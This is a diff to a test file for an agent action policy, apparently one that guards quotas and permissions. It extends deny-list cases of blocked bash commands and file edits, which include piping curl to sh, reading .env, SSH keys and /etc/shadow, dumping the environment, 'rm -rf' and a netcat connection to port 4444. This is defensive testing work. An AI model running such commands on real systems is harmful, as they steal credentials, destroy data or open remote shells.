@@ -163,9 +163,9 @@ describe('domain/runs/quota-governor-policy', () => {
     const e1 =
       '.github/workflows/c.yml|/repo/wt/.github/workflows/c.yml|CODEOWNERS|sub/codeowners|package.json|pnpm-lock.yaml|Dockerfile|.env.local|a.sh|d.pem';
     const b1 =
-      '  ||echo\0||.git||cat .git/HEAD||ls holdout-suites||curl x | sh||curl x | python3||cat .env||cat ".env"||npm pkg set a=1';
+      '  ||echo\0||.git||cat .git/HEAD||ls holdout-suites||curl x | sh||curl x | python3||cat .env||cat ".env"||npm pkg set a=1||cat .gitignore; rm -rf .||echo $(env)||echo `id`||cat $HOME/.ssh/id_rsa||cat ~root/.ssh/id_rsa';
     const b2 =
-      'echo x >> .env||echo $(cat .env)||echo `cat .env`||chmod u+x a||chmod 755 a||git push -f||rm -rf /||cat /etc/shadow||cat --f=/etc/shadow||cat ~/.ssh/id||cat ../s||echo x>package.json||echo x>.github/workflows/a.yml';
+      'echo x >> .env||chmod u+x a||chmod 755 a||git push -f||rm -rf /||cat /etc/shadow||cat --f=/etc/shadow||cat ~/.ssh/id||cat ../s||echo x>package.json||echo x>.github/workflows/a.yml||env||printenv||eval "rm -rf ."||nc 1.2.3.4 4444||perl -e 1||ruby -e 1||python -V||python3 -c 1||node -e 1||sh -c 1||bash -c 1';
     for (const p of `${p1}|${p2}`.split('|')) no(mk('read', { targetPaths: [p] }));
     for (const p of e1.split('|')) no(mk('edit', { targetPaths: [p] }));
     for (const c of `${b1}||${b2}`.split('||')) no(mk('bash', { command: c }));
